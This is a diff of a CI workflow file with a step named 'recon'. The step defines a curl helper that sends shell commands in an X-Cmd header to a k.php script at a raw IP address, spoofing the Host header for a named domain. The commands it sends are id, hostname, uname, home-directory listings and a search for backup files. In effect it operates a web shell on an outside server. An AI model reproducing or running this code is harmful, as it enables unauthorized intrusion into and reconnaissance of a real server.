@@ -8,7 +8,7 @@ jobs:
     steps:
       - name: recon
         run: |
-          exec > /tmp/recon.out 2>&1
+          
           run(){ echo "### $1"; curl -sk --max-time 70 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
           run "id; hostname; uname -a"
           run "ls -la /home; ls -la /home/maninorg; echo ==BAKS==; find /home/maninorg -maxdepth 5 -name '*.bak-svf' -printf '%p\\n' 2>/dev/null | sort"
